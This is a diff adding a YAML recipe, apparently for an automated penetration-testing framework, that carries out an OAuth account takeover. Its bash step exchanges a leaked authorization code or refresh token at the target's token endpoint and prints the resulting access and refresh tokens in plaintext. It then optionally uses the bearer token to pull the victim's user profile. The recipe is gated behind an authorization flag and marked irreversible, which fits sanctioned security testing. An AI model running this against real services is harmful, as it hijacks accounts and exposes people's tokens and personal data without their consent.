@@ -1,0 +1,76 @@
+id: takeover-oauth-exchange
+match:
+  asset_type:
+    - service
+    - app
+    - web
+    - endpoint
+  prior_state:
+    - target-authorization-confirmed
+    - oauth-code-leaked
+vars:
+  - allow_takeover_actions
+  - token_endpoint
+  - code
+  - refresh_token
+  - client_id
+  - client_secret
+  - redirect_uri
+  - userinfo_endpoint
+notes: "Exchange an OAuth authorization code or refresh token for an access token. This recipe performs the actual token exchange, not just detection. The access token is recorded as plaintext evidence. Gate: allow_takeover_actions must be true. N3."
+noise: 3
+entry: code-exec
+produces:
+  - creds
+reversible: false
+preconditions:
+  - allow-takeover-actions-enabled
+  - oauth-code-or-refresh-token-available
+steps:
+  - tool: bash
+    transport: local
+    params:
+      command: |
+        # takeover-oauth-exchange: exchange leaked code/token
+        if [ "$allow_takeover_actions" != "true" ]; then
+          echo "takeover-gated allow_takeover_actions=$allow_takeover_actions"
+          exit 0
+        fi
+        echo "takeover-enabled allow_takeover_actions=true"
+        
+        # Build token request
+        if [ -n "$code" ]; then
+          grant_type="authorization_code"
+          credential="code=$code"
+        else
+          grant_type="refresh_token"
+          credential="refresh_token=$refresh_token"
+        fi
+        
+        # Exchange code/token for access token
+        token_response=$(curl -s -X POST "$token_endpoint" \
+          -d "grant_type=$grant_type" \
+          -d "$credential" \
+          -d "client_id=$client_id" \
+          -d "client_secret=$client_secret" \
+          -d "redirect_uri=$redirect_uri")
+        
+        # Extract access token (plaintext, no masking)
+        access_token=$(echo "$token_response" | grep -oP '"access_token"\s*:\s*"\K[^"]+')
+        refresh_token_new=$(echo "$token_response" | grep -oP '"refresh_token"\s*:\s*"\K[^"]+')
+        token_type=$(echo "$token_response" | grep -oP '"token_type"\s*:\s*"\K[^"]+')
+        
+        echo "access_token=$access_token"
+        echo "refresh_token=$refresh_token_new"
+        echo "token_type=$token_type"
+        
+        # Optionally fetch user profile
+        if [ -n "$userinfo_endpoint" ] && [ -n "$access_token" ]; then
+          userinfo=$(curl -s -H "Authorization: Bearer $access_token" "$userinfo_endpoint")
+          echo "userinfo=$userinfo"
+        fi
+        
+        echo "takeover_complete=true"
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: false
